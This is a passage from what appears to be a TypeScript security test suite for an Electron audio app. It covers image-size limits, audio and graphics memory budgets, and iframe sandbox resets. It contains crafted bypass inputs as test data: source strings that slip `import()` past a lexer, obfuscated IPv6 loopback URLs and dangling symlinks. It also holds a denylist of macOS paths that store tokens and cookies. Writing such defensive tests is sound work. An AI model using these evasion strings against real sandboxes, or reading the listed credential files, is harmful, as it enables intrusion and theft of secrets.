+    0x00, 0x00, // inter-block NUL padding skipped by Skia/Wuffs
+    0x2c, 0, 0, 0, 0, 0x00, 0x40, 0x00, 0x40, 0x00,
+    0x02, 0x02, 0x4c, 0x01, 0x00, 0x3b,
+  ]);
+  const padInsp = inspectEncodedImageDimensions(gifWithPad);
+  assert.deepEqual(padInsp, { ok: true, width: 16384, height: 16384, format: "gif", aspectUncertain: true });
+
+  // Unexpected GIF block introducer must fail closed rather than breaking out with 1x1 dimensions.
+  const gifBadIntro = new Uint8Array([
+    0x47, 0x49, 0x46, 0x38, 0x39, 0x61, 1, 0, 1, 0, 0, 0, 0,
+    0xfe,
+    0x2c, 0, 0, 0, 0, 0x00, 0x40, 0x00, 0x40, 0x00,
+    0x02, 0x00, 0x3b,
+  ]);
+  assert.equal(inspectEncodedImageDimensions(gifBadIntro).ok, false, "unexpected GIF block introducer must fail closed");
+
+  // Truncated GIF image descriptor and truncated sub-block must fail closed.
+  const gifTruncDesc = new Uint8Array([0x47, 0x49, 0x46, 0x38, 0x39, 0x61, 1, 0, 1, 0, 0, 0, 0, 0x2c, 0, 0, 0]);
+  assert.equal(inspectEncodedImageDimensions(gifTruncDesc).ok, false, "truncated GIF descriptor must fail closed");
+  const gifTruncSub = new Uint8Array([
+    0x47, 0x49, 0x46, 0x38, 0x39, 0x61, 1, 0, 1, 0, 0, 0, 0,
+    0x2c, 0, 0, 0, 0, 4, 0, 4, 0, 0, 0x02, 0x10, 0x01, 0x02,
+  ]);
+  assert.equal(inspectEncodedImageDimensions(gifTruncSub).ok, false, "truncated GIF sub-block must fail closed");
+
+  // 3. Isolated subprocess runtime tests for:
+  //    a) AudioWorkletNode default channelCountMode="clamped-max", explicit "max" 32-ch billing, and post-construction setters
+  //    b) float16 (8 BPP) accounting across transferToImageBitmap, createPattern, createImageBitmap, and transferFromImageBitmap
+  //    c) <audio>/<video> setAttribute("src", ...) defense-in-depth rejection
+  const audioBudgetUrl = pathToFileURL(join(process.cwd(), "shared", "audio-budget.ts")).href;
+  const gfxBudgetUrl = pathToFileURL(join(process.cwd(), "shared", "graphics-budget.ts")).href;
+  const script = `
+    import assert from "node:assert/strict";
+    import { installAudioAllocationGuards, AUDIO_WORKLET_NODE_SAMPLES_PER_CHANNEL } from ${JSON.stringify(audioBudgetUrl)};
+    import { installGraphicsAllocationGuards } from ${JSON.stringify(gfxBudgetUrl)};
+
+    // A. AudioWorkletNode channelCount / channelCountMode budget accounting.
+    class FakeAudioNode {
+      _cc = 2;
+      _ccm = "max";
+      get channelCount() { return this._cc; }
+      set channelCount(v) { this._cc = v; }
+      get channelCountMode() { return this._ccm; }
+      set channelCountMode(v) { this._ccm = v; }
+    }
+    class FakeAudioWorkletNode extends FakeAudioNode {
+      constructor(_ctx, _name, opts) {
+        super();
+        if (opts && opts.channelCount !== undefined) this._cc = opts.channelCount;
+        if (opts && opts.channelCountMode !== undefined) this._ccm = opts.channelCountMode;
+      }
+    }
+    globalThis.AudioNode = FakeAudioNode;
+    globalThis.AudioWorkletNode = FakeAudioWorkletNode;
+    const audioBudget = installAudioAllocationGuards({ maxSamples: 10_000_000 });
+    const wn1 = new globalThis.AudioWorkletNode({}, "proc", { numberOfInputs: 32, numberOfOutputs: 32, channelCount: 1 });
+    assert.equal(wn1.channelCountMode, "clamped-max", "omitted channelCountMode must clamp to clamped-max");
+    assert.equal(audioBudget.liveSamples(), (32 + 32) * AUDIO_WORKLET_NODE_SAMPLES_PER_CHANNEL);
+    wn1.channelCount = 16;
+    assert.equal(audioBudget.liveSamples(), (32 * 16 + 32 * 16) * AUDIO_WORKLET_NODE_SAMPLES_PER_CHANNEL);
+    wn1.channelCountMode = "max";
+    assert.equal(audioBudget.liveSamples(), (32 * 32 + 32 * 32) * AUDIO_WORKLET_NODE_SAMPLES_PER_CHANNEL);
+    // Exceeding cumulative budget via channelCountMode="max" or channelCount=32 must throw and keep previous state.
+    const wn2 = new globalThis.AudioWorkletNode({}, "proc", { numberOfInputs: 32, numberOfOutputs: 32, channelCount: 1 });
+    assert.throws(() => { wn2.channelCountMode = "max"; }, /budget/i);
+    assert.equal(wn2.channelCountMode, "clamped-max");
+
+    // B. float16 (8 BPP) accounting across transferToImageBitmap, createPattern, createImageBitmap, and transferFromImageBitmap.
+    class FakeImageBitmap {
+      constructor(w, h) { this._w = w; this._h = h; }
+      get width() { return this._w; }
+      get height() { return this._h; }
+      close() {}
+    }
+    class FakeImageData {
+      constructor(w, h, opts) {
+        this._w = w; this._h = h;
+        this._pf = opts?.pixelFormat ?? "rgba-unorm8";
+      }
+      get width() { return this._w; }
+      get height() { return this._h; }
+      get pixelFormat() { return this._pf; }
+    }
+    class Fake2dCtx {
+      createPattern(_src, _rep) { return {}; }
+    }
+    class FakeBitmapCtx {
+      transferFromImageBitmap(_bm) {}
+    }
+    class FakeOffscreenCanvas {
+      constructor(w, h) { this._w = w; this._h = h; }
+      get width() { return this._w; }
+      get height() { return this._h; }
+      set width(v) { this._w = v; }
+      set height(v) { this._h = v; }
+      getContext(id, _opts) { return id === "bitmaprenderer" ? new FakeBitmapCtx() : new Fake2dCtx(); }
+      transferToImageBitmap() { return new FakeImageBitmap(this._w, this._h); }
+    }
+    class FakeElement {
+      constructor(localName) { this._localName = localName; }
+      get localName() { return this._localName; }
+      setAttribute() {}
+    }
+    class FakeHTMLCanvasElement extends FakeElement {
+      constructor() { super("canvas"); this._w = 1; this._h = 1; }
+      get width() { return this._w; }
+      get height() { return this._h; }
+      set width(v) { this._w = v; }
+      set height(v) { this._h = v; }
+    }
+    globalThis.Element = FakeElement;
+    globalThis.HTMLCanvasElement = FakeHTMLCanvasElement;
+    globalThis.ImageBitmap = FakeImageBitmap;
+    globalThis.ImageData = FakeImageData;
+    globalThis.OffscreenCanvasRenderingContext2D = Fake2dCtx;
+    globalThis.ImageBitmapRenderingContext = FakeBitmapCtx;
+    globalThis.OffscreenCanvas = FakeOffscreenCanvas;
+    globalThis.createImageBitmap = async (src) => new FakeImageBitmap(src.width, src.height);
+
+    const gg = installGraphicsAllocationGuards({ maxDim: 4096, maxGraphicsBytes: 600 * 1024 * 1024 });
+    const oc = new globalThis.OffscreenCanvas(4096, 4096);
+    const ctx2d = oc.getContext("2d", { pixelFormat: "float16" });
+    const f16Size = 4096 * 4096 * 8;
+    assert.equal(gg.graphics.liveBytes(), f16Size, "float16 OffscreenCanvas must bill 8 BPP");
+    const bm1 = oc.transferToImageBitmap();
+    assert.equal(gg.graphics.liveBytes(), f16Size * 2, "transferToImageBitmap from float16 canvas must bill 8 BPP");
+    const pat = ctx2d.createPattern(oc, "repeat");
+    assert.ok(pat);
+    assert.equal(gg.graphics.liveBytes(), f16Size * 3, "createPattern from float16 canvas must bill 8 BPP");
+    const bm2 = await globalThis.createImageBitmap(bm1);
+    assert.equal(gg.graphics.liveBytes(), f16Size * 4, "createImageBitmap from float16 ImageBitmap must bill 8 BPP");
+    const bctx = new FakeBitmapCtx();
+    bctx.transferFromImageBitmap(bm2);
+    assert.equal(gg.graphics.liveBytes(), f16Size * 4, "transferFromImageBitmap of float16 ImageBitmap must retain 8 BPP billing");
+    const f16Data = new globalThis.ImageData(1024, 1024, { pixelFormat: "rgba-float16" });
+    const beforeIdBm = gg.graphics.liveBytes();
+    const bm3 = await globalThis.createImageBitmap(f16Data);
+    assert.equal(gg.graphics.liveBytes() - beforeIdBm, 1024 * 1024 * 8, "createImageBitmap from rgba-float16 ImageData must bill 8 BPP");
+    bm1.close();
+    bm3.close();
+
+    // C. <audio>/<video> setAttribute("src", ...) defense-in-depth rejection.
+    const fakeVideo = new FakeElement("video");
+    const fakeAudio = new FakeElement("audio");
+    assert.throws(() => fakeVideo.setAttribute("src", "blob:null/123"), /audio.*video/i);
+    assert.throws(() => fakeAudio.setAttribute("src", "data:audio/wav;base64,AAAA"), /audio.*video/i);
+    assert.throws(() => fakeVideo.setAttribute("poster", "blob:null/123"), /audio.*video/i);
+
+    console.log("PASS69_UNIT_OK");
+  `;
+  const run = spawnSync(process.execPath, ["--input-type=module", "-e", script], { encoding: "utf8", timeout: 15000 });
+  assert.equal(run.status, 0, `Pass 69 unit subprocess failed:\n${run.stderr}`);
+  assert.equal(run.stdout.trim(), "PASS69_UNIT_OK");
+
+  // 4. CLI render-page claims __omnisynthClaimReseed once (never exposing globalThis.__omnisynthReseed)
+  //    and routes onsetHapsBounded probe slices through materializeGuardedStrudelHaps.
+  const renderPageSrc = readFileSync(join(process.cwd(), "cli", "render-page", "main.ts"), "utf8");
+  assert.match(renderPageSrc, /window\.__omnisynthClaimReseed/);
+  assert.doesNotMatch(renderPageSrc, /window\.__omnisynthReseed/);
+  assert.match(renderPageSrc, /const probeMat = materializeGuardedStrudelHaps\(probe,/);
+});
+
+test("Pass 70: postfix ++/-- worklet lexer bypass, bridge generate queue/memory budget, baseline NodeList/CharacterData/Document reset, IPv6 6to4/Teredo/NAT64 loopback, and dangling manifest symlinks", () => {
+  // 1. Worklet module analyzer & assertNoDynamicImport must dual-verify same-line postfix ++/--
+  //    after contextual `await`, `yield`, and `for (await|yield of ...)` across both immediate
+  //    division `/` and newline-following block/function/class declarations.
+  const analyze = createWorkletModuleAnalyzer();
+  const mustReject = [
+    "let await = 1; await++ / 1; import(u); 1 / 1",
+    '"use strict"; function f(await) { await-- / 1; import(u); 1 / 1 }',
+    "let yield = 1; yield++ / 1; import(u); 1 / 1",
+    "let await = 1; await++\n{} / '/; import(u); /' /",
+    "let await = 1; await++\nfunction f(){} / '/; import(u); /' /",
+    "let await = 1; await++\nclass C{} / '/; import(u); /' /",
+    "let await = 1; await++\nasync function f(){} / '/; import(u); /' /",
+    "let yield = 1; yield++\n{} / '/; import(u); /' /",
+    "let yield = 1; yield++\nfunction f(){} / '/; import(u); /' /",
+    "let yield = 1; yield++\nclass C{} / '/; import(u); /' /",
+    "export async function f(of) { for (await of++ / 1; 0 && import(u); 1 / 1) {} }",
+    "export function* g(of) { for (yield of++ / 1; 0 && import(u); 1 / 1) {} }",
+    "export async function h(of) { for (await of++ / 1; console.log(import.meta.url); 1 / 1) {} }",
+  ];
+  for (const src of mustReject) {
+    assert.throws(() => analyze(src), /import|Ambiguous|Unterminated/i, `worklet analyzer must reject: ${src}`);
+  }
+  for (const okSrc of [
+    "let await = 1; await++ / 2 + 1 / 2",
+    "export async function f(of) { for (await of++ / 2; 1 / 2; ) {} }",
+    "export async function f(x) { return await ++x; }",
+    "export function* g(x) { yield ++x; }",
+    "for (const x of arr) { await ++y; }",
+    // More than 16 valid `await ++x` / `yield ++x` prefix expressions must not trip the ambiguity cap.
+    `export async function many(x) { ${Array.from({ length: 24 }, () => "await ++x;").join(" ")} }`,
+    `export function* manyGen(x) { ${Array.from({ length: 24 }, () => "yield ++x;").join(" ")} }`,
+  ]) {
+    assert.doesNotThrow(() => analyze(okSrc), `benign code must pass: ${okSrc}`);
+  }
+
+  // 2. Bridge generate budget must cap queued generates and retained inline attachment bytes
+  //    independently of wait:false ACK timeouts, and release on reply or renderer reset.
+  {
+    assert.equal(MAX_QUEUED_BRIDGE_GENERATES, 2);
+    assert.equal(MAX_QUEUED_BRIDGE_INLINE_BYTES, 96 * 1024 * 1024);
+    const budget = createBridgeGenerateBudget();
+    assert.deepEqual(budget.tryReserve("c1", 60 * 1024 * 1024), { ok: true });
+    assert.equal(budget.activeCount(), 1);
+    assert.equal(budget.queuedBytes(), 60 * 1024 * 1024);
+    // Second large inline payload exceeds 96 MiB aggregate cap even while queue has 1 free slot.
+    assert.deepEqual(budget.tryReserve("c2", 40 * 1024 * 1024), { ok: false, reason: "memory_budget" });
+    // Smaller second payload fits within both caps.
+    assert.deepEqual(budget.tryReserve("c2", 10 * 1024 * 1024), { ok: true });
+    assert.equal(budget.activeCount(), 2);
+    // Third generate rejected by queue cap even with 0 inline bytes.
+    assert.deepEqual(budget.tryReserve("c3", 0), { ok: false, reason: "queue_full" });
+    // Releasing c1 frees both its slot and its 60 MiB inline reservation.
+    budget.release("c1");
+    assert.equal(budget.activeCount(), 1);
+    assert.equal(budget.queuedBytes(), 10 * 1024 * 1024);
+    assert.deepEqual(budget.tryReserve("c3", 50 * 1024 * 1024), { ok: true });
+    budget.clear();
+    assert.equal(budget.activeCount(), 0);
+    assert.equal(budget.queuedBytes(), 0);
+
+    const bridgeSrc = readFileSync(join(process.cwd(), "electron", "bridge.ts"), "utf8");
+    assert.match(bridgeSrc, /this\.generateBudget\.tryReserve\(callId, prepared\.retainedInlineBytes\)/);
+    assert.match(bridgeSrc, /this\.generateBudget\.release\(reply\.id\)/);
+    // Both wait:true HTTP /generate and MCP omnisynth_generate must release budget in finally on timeout.
+    assert.equal(
+      (bridgeSrc.match(/finally\s*\{\s*this\.generateBudget\.release\(callId\);/g) ?? []).length,
+      2,
+      "both HTTP /generate wait:true and MCP omnisynth_generate must release generateBudget in finally",
+    );
+    assert.match(bridgeSrc, /resetRendererState\(\): void/);
+    assert.match(bridgeSrc, /if \(!dispatched\.ok\)/);
+    const mainSrc = readFileSync(join(process.cwd(), "electron", "main.ts"), "utf8");
+    assert.match(mainSrc, /did-start-navigation[\s\S]{0,180}isMainFrame && !isInPlace[\s\S]{0,40}bridge\.resetRendererState\(\)/);
+    assert.match(mainSrc, /render-process-gone[\s\S]{0,80}bridge\.resetRendererState\(\)/);
+    assert.match(mainSrc, /win\.on\("closed"[\s\S]{0,80}bridge\.resetRendererState\(\)/);
+    const rendererBridgeSrc = readFileSync(join(process.cwd(), "src", "lib", "bridge.ts"), "utf8");
+    assert.match(rendererBridgeSrc, /MAX_QUEUED_BRIDGE_GENERATES/);
+    assert.match(rendererBridgeSrc, /bridgeGenerateGuard\.tryAcquire\(\)/);
+  }
+
+  // 3. `isBlockedLoopbackPortUrl` must block 6to4, Teredo, and non-/96 local-use NAT64 loopback embeddings.
+  assert.equal(isBlockedLoopbackPortUrl("http://[2002:7f00:1::]:41234/v1", [41234]), true);
+  assert.equal(isBlockedLoopbackPortUrl("http://[2002:0000:0000::]:41234/v1", [41234]), true);
+  assert.equal(isBlockedLoopbackPortUrl("http://[2002:0101:0101::]:41234/v1", [41234]), false);
+  // Teredo client IPv4 127.0.0.1 obfuscated via XOR 0xffff => 80ff:fffe
+  assert.equal(isBlockedLoopbackPortUrl("http://[2001:0:4136:e378:8000:63bf:80ff:fffe]:41234/v1", [41234]), true);
+  assert.equal(isBlockedLoopbackPortUrl("http://[2001:0:4136:e378:8000:63bf:fefe:fefe]:41234/v1", [41234]), false);
+  assert.equal(isBlockedLoopbackPortUrl("http://[64:ff9b:1:7f00:1::100:1]:41234/v1", [41234]), true);
+
+  // 4. `stemPaths()` must reject dangling leaf and intermediate symlinks in `.stems.json` manifests.
+  {
+    const base = mkdtempSync(join(tmpdir(), "omnisynth-p70-stems-"));
+    try {
+      const stemsDir = join(base, "stems");
+      mkdirSync(stemsDir, { recursive: true });
+      const missingOutside = join(base, "nonexistent-outside.wav");
+      symlinkSync(missingOutside, join(stemsDir, "dangling.wav"));
+      writeFileSync(join(stemsDir, "mix.stems.json"), JSON.stringify({ stems: [{ file: "dangling.wav" }] }));
+      assert.throws(
+        () => stemPaths([stemsDir], join(stemsDir, "mix.wav")),
+        /escapes stems directory/,
+        "dangling leaf symlink in manifest must be rejected",
+      );
+
+      const missingOutsideDir = join(base, "nonexistent-outside-dir");
+      symlinkSync(missingOutsideDir, join(stemsDir, "sub"));
+      writeFileSync(join(stemsDir, "mix.stems.json"), JSON.stringify({ stems: [{ file: "sub/a.wav" }] }));
+      assert.throws(
+        () => stemPaths([stemsDir], join(stemsDir, "mix.wav")),
+        /escapes stems directory/,
+        "dangling intermediate dir symlink in manifest must be rejected",
+      );
+    } finally {
+      rmSync(base, { recursive: true, force: true });
+    }
+  }
+
+  // 5. Frame-sandbox unit subprocess: baseline doctype/Text/Attr `.childNodes` NodeList protection,
+  //    baseline CharacterData `.data` restoration, and direct Document child pruning on `resetEpoch()`.
+  const frameSandboxUrl = pathToFileURL(join(process.cwd(), "shared", "frame-sandbox.ts")).href;
+  const script = `
+    import assert from "node:assert/strict";
+    import { installGlobalDefineGuard, installScopedEventListeners } from ${JSON.stringify(frameSandboxUrl)};
+
+    class FakeNodeList {
+      constructor(items = []) { this._items = items; }
+      get length() { return this._items.length; }
+      item(i) { return this._items[i] ?? null; }
+    }
+    class FakeNode {
+      constructor(nodeType, nodeName) {
+        this._nodeType = nodeType;
+        this._nodeName = nodeName;
+        this._children = [];
+        this._childNodes = new FakeNodeList(this._children);
+        this.parentNode = null;
+      }
+      get nodeType() { return this._nodeType; }
+      get nodeName() { return this._nodeName; }
+      get firstChild() { return this._children[0] ?? null; }
+      get nextSibling() {
+        if (!this.parentNode) return null;
+        const idx = this.parentNode._children.indexOf(this);
+        return idx >= 0 ? (this.parentNode._children[idx + 1] ?? null) : null;
+      }
+      get childNodes() { return this._childNodes; }
+      get textContent() { return this._data ?? ""; }
+      set textContent(v) { this._data = String(v); }
+      appendChild(child) {
+        child.parentNode = this;
+        this._children.push(child);
+        return child;
+      }
+      removeChild(child) {
+        const idx = this._children.indexOf(child);
+        if (idx >= 0) { this._children.splice(idx, 1); child.parentNode = null; }
+        return child;
+      }
+    }
+    class FakeCharacterData extends FakeNode {
+      constructor(nodeType, nodeName, data) {
+        super(nodeType, nodeName);
+        this._data = data;
+      }
+      get data() { return this._data; }
+      set data(v) { this._data = String(v); }
+    }
+    class FakeAttr extends FakeNode {
+      constructor(name, value) {
+        super(2, name);
+        this._name = name;
+        this._value = value;
+      }
+      get namespaceURI() { return null; }
+      get name() { return this._name; }
+      get localName() { return this._name; }
+      get value() { return this._value; }
+    }
+    class FakeElement extends FakeNode {
+      constructor(tag, attrs = []) {
+        super(1, tag.toUpperCase());
+        this._attrs = attrs;
+        this.attributes = {
+          get length() { return attrs.length; },
+          item(i) { return attrs[i] ?? null; },
+        };
+      }
+      getAttribute(n) { return this._attrs.find((a) => a.name === n)?.value ?? null; }
+      setAttribute(n, v) {
+        const found = this._attrs.find((a) => a.name === n);
+        if (found) found._value = String(v);
+        else this._attrs.push(new FakeAttr(n, String(v)));
+      }
+      removeAttribute(n) {
+        const idx = this._attrs.findIndex((a) => a.name === n);
+        if (idx >= 0) this._attrs.splice(idx, 1);
+      }
+    }
+    class FakeDocument extends FakeNode {
+      constructor() {
+        super(9, "#document");
+        this.doctype = new FakeNode(10, "html");
+        this.documentElement = new FakeElement("html", [new FakeAttr("lang", "en")]);
+        this.head = new FakeElement("head");
+        this.body = new FakeElement("body");
+        this.wsText = new FakeCharacterData(3, "#text", "\\n");
+        this.headComment = new FakeCharacterData(8, "#comment", "baseline");
+        this.head.appendChild(this.headComment);
+        this.documentElement.appendChild(this.head);
+        this.documentElement.appendChild(this.wsText);
+        this.documentElement.appendChild(this.body);
+        this.appendChild(this.doctype);
+        this.appendChild(this.documentElement);
+      }
+    }
+
+    const doc = new FakeDocument();
+    globalThis.Node = FakeNode;
+    globalThis.CharacterData = FakeCharacterData;
+    globalThis.Element = FakeElement;
+    globalThis.Attr = FakeAttr;
+    globalThis.Document = FakeDocument;
+    globalThis.document = doc;
+
+    const defineGuard = installGlobalDefineGuard({ label: "test", target: globalThis });
+    defineGuard.enable();
+    const scoped = installScopedEventListeners({
+      target: globalThis,
+      pruneAddedDomNodes: true,
+    });
+
+    // A. Baseline doctype/Text/Attr .childNodes must block non-configurable defines & scrub expandos.
+    for (const [name, nl] of [
+      ["doctype.childNodes", doc.doctype.childNodes],
+      ["wsText.childNodes", doc.wsText.childNodes],
+      ["attr.childNodes", doc.documentElement.attributes.item(0).childNodes],
+    ]) {
+      assert.throws(
+        () => Object.defineProperty(nl, "pinned", { value: 1, configurable: false }),
+        TypeError,
+        name + " must block non-configurable defineProperty",
+      );
+      nl.leaked = "epoch1";
+    }
+
+    // B. Epoch 1 mutates baseline Text/Comment .data and appends a Comment directly to document.
+    doc.wsText.data = '{"secret":"epoch1"}';
+    doc.headComment.data = "mutated";
+    const injectedDocComment = new FakeCharacterData(8, "#comment", "doc-level-secret");
+    doc.appendChild(injectedDocComment);
+
+    scoped.resetEpoch();
+    defineGuard.scrubBlockedProtos();
+
+    assert.equal(doc.doctype.childNodes.leaked, undefined, "doctype.childNodes expando must be scrubbed");
+    assert.equal(doc.wsText.childNodes.leaked, undefined, "Text.childNodes expando must be scrubbed");
+    assert.equal(doc.documentElement.attributes.item(0).childNodes.leaked, undefined, "Attr.childNodes expando must be scrubbed");
+    assert.equal(doc.wsText.data, "\\n", "baseline Text.data must be restored on resetEpoch");
+    assert.equal(doc.headComment.data, "baseline", "baseline Comment.data must be restored on resetEpoch");
+    assert.equal(doc._children.includes(injectedDocComment), false, "direct document child comment must be pruned on resetEpoch");
+    assert.equal(doc._children.includes(doc.doctype), true, "baseline doctype must remain intact");
+    assert.equal(doc._children.includes(doc.documentElement), true, "baseline documentElement must remain intact");
+
+    // C. Baseline document subtree exceeding MAX_HOST_DOM_DEPTH must fail closed (not be swallowed by doc.childNodes walk).
+    const deepDoc = new FakeDocument();
+    let cur = deepDoc.body;
+    for (let d = 0; d < 70; d++) {
+      const next = new FakeElement("div");
+      cur.appendChild(next);
+      cur = next;
+    }
+    const deepTarget = { document: deepDoc, Object, Reflect };
+    assert.throws(
+      () => installGlobalDefineGuard({ label: "deep-test", target: deepTarget }).enable(),
+      /exceeds host-collection guard bounds/i,
+    );
+
+    console.log("PASS70_FRAME_OK");
+  `;
+  const run = spawnSync(process.execPath, ["--input-type=module", "-e", script], { encoding: "utf8", timeout: 15000 });
+  assert.equal(run.status, 0, `Pass 70 frame subprocess failed:\n${run.stderr}`);
+  assert.equal(run.stdout.trim(), "PASS70_FRAME_OK");
+});
+
+test("Pass 72: Ditto logout/deviceLogin synchronous credential wipe before async revocation, custom.keyBaseUrl binding, and broadened macOS ~/Library attachment denylist", () => {
+  // 1. Ditto logout() and deviceLogin() commit must snapshot revocation metadata, advance loginGeneration,
+  //    and wipe/commit secrets synchronously BEFORE awaiting remote DELETE revocation.
+  const dittoSrc = readFileSync(resolve(process.cwd(), "electron/ditto.ts"), "utf8");
+  const logoutMatch = dittoSrc.match(/export async function logout\(\): Promise<void> \{([\s\S]*?)\n\}/);
+  assert.ok(logoutMatch, "logout() must exist in electron/ditto.ts");
+  const logoutBody = logoutMatch[1];
+  const delIdx = logoutBody.indexOf("updateSecrets(");
+  const revokeIdx = logoutBody.indexOf("await revokeKeySnapshot(");
+  assert.ok(delIdx >= 0 && revokeIdx > delIdx, "logout() must delete secrets synchronously before awaiting remote revocation");
+
+  const loginOkMatch = dittoSrc.match(/case "ok": \{([\s\S]*?)return;\s*\}/);
+  assert.ok(loginOkMatch, "deviceLogin ok branch must exist in electron/ditto.ts");
+  const loginOkBody = loginOkMatch[1];
+  const genBumpIdx = loginOkBody.indexOf("loginGeneration++;");
+  const commitIdx = loginOkBody.indexOf("updateSecrets(");
+  const loginRevokeIdx = loginOkBody.indexOf("await revokeKeySnapshot(");
+  assert.ok(
+    genBumpIdx >= 0 && commitIdx > genBumpIdx && loginRevokeIdx > commitIdx,
+    "deviceLogin() must advance loginGeneration and commit new account key synchronously before awaiting previous key revocation",
+  );
+
+  // Settings.tsx signOut() must set busy state so concurrent endpoint actions are disabled while signing out.
+  const settingsSrc = readFileSync(resolve(process.cwd(), "src/components/Settings.tsx"), "utf8");
+  const signOutMatch = settingsSrc.match(/async function signOut\(\): Promise<void> \{([\s\S]*?)\n  \}/);
+  assert.ok(signOutMatch, "signOut() must exist in Settings.tsx");
+  assert.match(signOutMatch[1], /setBusy\("Signing out/);
+  assert.match(signOutMatch[1], /finally\s*\{\s*setBusy\(null\);/);
+
+  // 2. custom.key is origin/path-bound via custom.keyBaseUrl and purged even when custom.baseUrl is missing/undecryptable.
+  const mainSrc = readFileSync(resolve(process.cwd(), "electron/main.ts"), "utf8");
+  const providersSrc = readFileSync(resolve(process.cwd(), "electron/providers.ts"), "utf8");
+  assert.match(mainSrc, /"custom\.keyBaseUrl": boundBaseUrl/);
+  assert.match(mainSrc, /del:\s*\["custom\.key", "custom\.keyBaseUrl"\]/);
+  const prevBaseBlock = mainSrc.match(/if \(prevBaseUrl\) \{([\s\S]*?)\n    \}/);
+  assert.ok(prevBaseBlock, "prevBaseUrl normalization block must exist");
+  assert.doesNotMatch(
+    prevBaseBlock[1],
+    /clearCustomKey/,
+    "providersSetCustom must not gate clearCustomKey inside if (prevBaseUrl)",
+  );
+  assert.match(providersSrc, /getSecret\("custom\.keyBaseUrl"\)/);
+  assert.match(providersSrc, /hasRawSecretEntry\("custom\.keyBaseUrl"\)/);
+  assert.match(providersSrc, /boundBaseUrl === info\.baseUrl \? getSecret\("custom\.key"\) : undefined/);
+  assert.match(providersSrc, /setSecret\("custom\.keyBaseUrl", info\.baseUrl\)/);
+
+  // 3. Broadened macOS ~/Library attachment denylist blocks Containers, Preferences, Caches, Accounts, HTTPStorages, WebKit, Logs, and unlisted Application Support apps.
+  const home = "/Users/testuser";
+  const attachOpts = {
+    home,
+    resolveReal: (p: string) => p,
+    isRegularFile: () => true,
+  };
+  for (const blocked of [
+    `${home}/Library/Containers/com.example.app/Data/tokens.json`,
+    `${home}/Library/Preferences/com.example.plist.txt`,
+    `${home}/Library/Caches/com.example.app/session.json`,
+    `${home}/Library/Accounts/accounts.txt`,
+    `${home}/Library/HTTPStorages/com.example/cookies.txt`,
+    `${home}/Library/WebKit/WebsiteData/local.json`,
+    `${home}/Library/Logs/app.txt`,
+    `${home}/Library/Application Support/Discord/Local Storage/token.txt`,
+    `${home}/Library/Application Support/Postman/config.json`,
+  ]) {
+    assert.equal(resolveAllowedBridgeAttachmentPath(blocked, attachOpts).ok, false, `must block ${blocked}`);
+  }
+  assert.equal(
+    resolveAllowedBridgeAttachmentPath(`${home}/Music/stems/notes.txt`, attachOpts).ok,
+    true,
+    "ordinary ~/Music files must remain allowed",
+  );
+});
+
+test("Pass 73: SVG blob/whitespace drawImage/createPattern/createImageBitmap scale guards, fragmented AVIF rejection, sealed WebIDL sequences, frame-sandbox resets/AI lockdown, and Ditto generation/origin/router-port guards", async () => {
+  const { spawnSync } = await import("node:child_process");
+  const { pathToFileURL } = await import("node:url");
+  const { inspectEncodedImageDimensions } = await import("../../shared/graphics-budget.ts");
+  const { DEFAULT_BLOCKED_GLOBALS, BLOCKED_NAVIGATOR_GETTERS } = await import("../../shared/frame-sandbox.ts");
+  const graphicsUrl = pathToFileURL(resolve(process.cwd(), "shared/graphics-budget.ts")).href;
+  const audioUrl = pathToFileURL(resolve(process.cwd(), "shared/audio-budget.ts")).href;
+  const frameUrl = pathToFileURL(resolve(process.cwd(), "shared/frame-sandbox.ts")).href;
+
+  // 1. Graphics: revoked/GC'd blob: SVG URLs, whitespace-prefixed data: image/svg+xml URLs,
+  //    createPattern(svgImg), createImageBitmap(svgImg, ...), and setLineDash sealed sequence.
+  const gfxScript = `
+    import assert from "node:assert/strict";
+    import { installGraphicsAllocationGuards } from ${JSON.stringify(graphicsUrl)};
+
+    class MockImage {
+      constructor() { this._src = ""; this._srcset = ""; this._currentSrc = ""; this._nw = 10; this._nh = 10; }
+      get src() { return this._src; }
+      set src(v) { this._src = String(v); this._currentSrc = this._src; }
+      get srcset() { return this._srcset; }
+      set srcset(v) {
+        this._srcset = String(v);
+        const first = this._srcset.trim().split(/[\\s,]+/)[0] || "";
+        if (first) this._currentSrc = first;
+      }
+      get currentSrc() { return this._currentSrc; }
+      get naturalWidth() { return this._nw; }
+      get naturalHeight() { return this._nh; }
+      get width() { return this._nw; }
+      get height() { return this._nh; }
+    }
+    let receivedDash = null;
+    class MockCtx2D {
+      getTransform() { return { a: 1, b: 0, c: 0, d: 1 }; }
+      drawImage() { return "drawn"; }
+      createPattern() { return { tag: "pattern" }; }
+      setLineDash(segs) {
+        // Simulate WebIDL sequence<unrestricted double> consuming [Symbol.iterator].
+        receivedDash = Array.from(segs);
+      }
+      save() {}
+      restore() {}
+      reset() {}
+    }
+    let blobSeq = 0;
+    globalThis.HTMLImageElement = MockImage;
+    globalThis.CanvasRenderingContext2D = MockCtx2D;
+    Object.defineProperty(globalThis.URL, "createObjectURL", {
+      configurable: true,
+      writable: true,
+      value() { return "blob:https://app.test/" + (++blobSeq); },
+    });
+    Object.defineProperty(globalThis.URL, "revokeObjectURL", {
+      configurable: true,
+      writable: true,
+      value() {},
+    });
+    let bitmapCalls = 0;
+    globalThis.createImageBitmap = async () => { bitmapCalls++; return { width: 10, height: 10, close() {} }; };
+
+    installGraphicsAllocationGuards();
+    const ctx = new MockCtx2D();
+
+    // 1a. Space-prefixed data: image/svg+xml must be treated as SVG and rejected past 64x scale.
+    const svgSpaceImg = new MockImage();
+    svgSpaceImg.src = "data: image/svg+xml,<svg xmlns='http://www.w3.org/2000/svg' width='10' height='10'/>";
+    assert.throws(
+      () => ctx.drawImage(svgSpaceImg, 0, 0, 1, 1, 0, 0, 1000, 1000),
+      /SVG magnification scale exceeds safety limit/i,
+      "whitespace-prefixed data: image/svg+xml must enforce MAX_SVG_TRANSFORM_SCALE",
+    );
+
+    // 1b. Revoked SVG blob: URL must remain treated as SVG on drawImage, while revoked raster PNG stays allowed.
+    const svgBlob = new Blob(["<svg xmlns='http://www.w3.org/2000/svg' width='10' height='10'/>"], { type: "image/svg+xml" });
+    const svgUrl = URL.createObjectURL(svgBlob);
+    const svgBlobImg = new MockImage();
+    svgBlobImg.src = svgUrl;
+    URL.revokeObjectURL(svgUrl);
+    assert.throws(
+      () => ctx.drawImage(svgBlobImg, 0, 0, 1, 1, 0, 0, 1000, 1000),
+      /SVG magnification scale exceeds safety limit/i,
+      "revoked SVG blob: URL must still enforce MAX_SVG_TRANSFORM_SCALE",
+    );
+
